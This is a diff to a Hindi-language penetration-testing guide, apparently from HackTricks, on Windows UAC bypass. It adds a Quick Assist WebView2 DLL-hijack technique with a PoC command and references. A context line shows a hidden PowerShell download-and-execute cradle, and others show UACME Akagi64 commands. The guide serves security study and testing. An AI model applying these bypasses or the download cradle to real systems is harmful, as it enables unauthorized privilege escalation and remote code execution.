@@ -182,7 +182,7 @@ runasadmin uac-cmstplua powershell.exe -nop -w hidden -c "IEX ((new-object net.w
 - यदि रॉ शेल विफल हो जाए, तो भोले-भाले `CreateProcess` रैपर के बजाय BOF / UACME कार्यान्वयन से दोबारा प्रयास करें।
 - अपेक्षा रखें कि चाइल्ड निष्पादन **अलग उन्नत प्रक्रिया** में होगा; कई BOF मौजूदा beacon को उसी प्रक्रिया में उन्नत नहीं करते।
 
-### KRBUACBypass
+### <span class="translation-source-anchor" id="krbuacbypass"></span>KRBUAC बायपास
 
 दस्तावेज़ीकरण और टूल [https://github.com/wh0amitz/KRBUACBypass](https://github.com/wh0amitz/KRBUACBypass) में
 
@@ -230,6 +230,16 @@ Akagi64.exe 85 C:\Windows\System32\cmd.exe
 ```
 
 तरीके 84 और 85 UIAccess/डेस्कटॉप इंटरैक्शन पर निर्भर करते हैं, इसलिए Session 0 या गैर-इंटरैक्टिव सेवा शेल से इनके बिना बदलाव के काम करने की अपेक्षा न करें। तीनों environment/protocol स्थिति में बदलाव करते हैं और DLL स्टेज करते हैं; कार्यान्वयन की जाँच करें और परीक्षण के बाद उन अवशेषों को हटा दें।<sup>[[3]](#references)[[9]](#references)</sup>
+
+### <span class="translation-source-anchor" id="quick-assist-webview2-loader-override-always-notify"></span>Quick Assist WebView2 लोडर ओवरराइड (हमेशा सूचित करें)
+
+क्लासिक UAC पर, हस्ताक्षरित UIAccess `QuickAssist.exe` **हमेशा सूचित करें** सेटिंग पर भी सहमति के प्रॉम्प्ट के बिना शुरू हो सकता है। इसका WebView2 लोडर प्रति-उपयोगकर्ता `HKCU\Software\Policies\Microsoft\Edge\WebView2\BrowserExecutableFolder` ओवरराइड स्वीकार करता है, जिसमें `QuickAssist.exe` स्ट्रिंग मान चुने गए फ़ोल्डर की ओर संकेत करता है। यदि उस फ़ोल्डर में `EBWebView\x64\EmbeddedBrowserWebView.dll` पर हमलावर की DLL मौजूद है (या 32-बिट बिल्ड के लिए `x86` पर), तो DLL हाई-इंटिग्रिटी UIAccess प्रक्रिया के भीतर लोड होती है। यह **अभी तक एडमिनिस्ट्रेटर टोकन नहीं है**: एडमिन विशेषाधिकार पाने के लिए, उसी डेस्कटॉप पर विंडो वाली किसी मौजूदा हाई-इंटिग्रिटी प्रक्रिया में जाएँ, या ऐसी सुलभ एलिवेटेड टास्क शुरू करें जो ऐसी प्रक्रिया बनाए, [UIAccess विंडो-हुक/प्रोसेस-हैंडल वर्कफ़्लो](../windows-local-privilege-escalation/uiaccess-admin-protection-bypass.md#why-uiaccess-enables-an-admin-protection-escape) का उपयोग करके।<sup>[[17]](#references)[[18]](#references)[[19]](#references)</sup>
+
+मूल PoC WebView2 DLL और संस्करण संसाधन को पैकेज करता है, अस्थायी ओवरराइड लिखता है, `ms-quick-assist:` लॉन्च करता है और बाद में अपने आर्टिफ़ैक्ट हटा देता है। PoC और उसकी नमूना DLL बनाएँ, फिर Quick Assist और WebView2 इंस्टॉल किए गए इंटरैक्टिव क्लाइंट सत्र से परीक्षण करें; UACME में विधि **81** एक अन्य कार्यान्वयन है। मौजूदा **Administrator Protection** बिल्ड पर यह काम करेगा, ऐसा न मानें: Microsoft ने UIAccess लॉन्च को फ़िल्टर किए गए शैडो-एडमिन टोकन का उपयोग करने के लिए बदल दिया है, जिससे इस लोडर ओवरराइड के लिए साझा उपयोगकर्ता-प्रोफ़ाइल की पूर्वशर्त हट जाती है।<sup>[[17]](#references)[[3]](#references)[[19]](#references)</sup>
+
+```cmd
+QuickAssist_UAC_Bypass.exe OskSupport.dll
+```
 
 ### <span class="translation-source-anchor" id="uac-bypass--fodhelperexe-registry-hijack"></span>UAC बायपास – fodhelper.exe (रजिस्ट्री हाइजैक)
 
@@ -434,3 +444,7 @@ logman stop AdminProtectionTrace -ets
 - [14] [LOLBAS – ComputerDefaults.exe](https://lolbas-project.github.io/lolbas/Binaries/ComputerDefaults/)
 - [15] [Atredis – वाल्व को चालू करना](https://atredis.com/blog/2026/10/28/turning-the-valve)
 - [16] [Atredis – वाल्व को चालू करने के PoC](https://github.com/atredispartners/proof-of-concept/tree/main/turning-the-valve/code)
+- [17] [QuickAssist UAC बायपास मूल PoC](https://github.com/R41N3RZUF477/QuickAssist_UAC_Bypass)
+- [18] [Microsoft Edge WebView2 BrowserExecutableFolder नीति](https://learn.microsoft.com/en-us/deployedge/microsoft-edge-webview-policies)
+- [19] [Project Zero – UI Access का दुरुपयोग करके Administrator Protection को बायपास करना](https://projectzero.google/2026/02/windows-administrator-protection.html)
+{{#include ../../banners/hacktricks-training.md}}
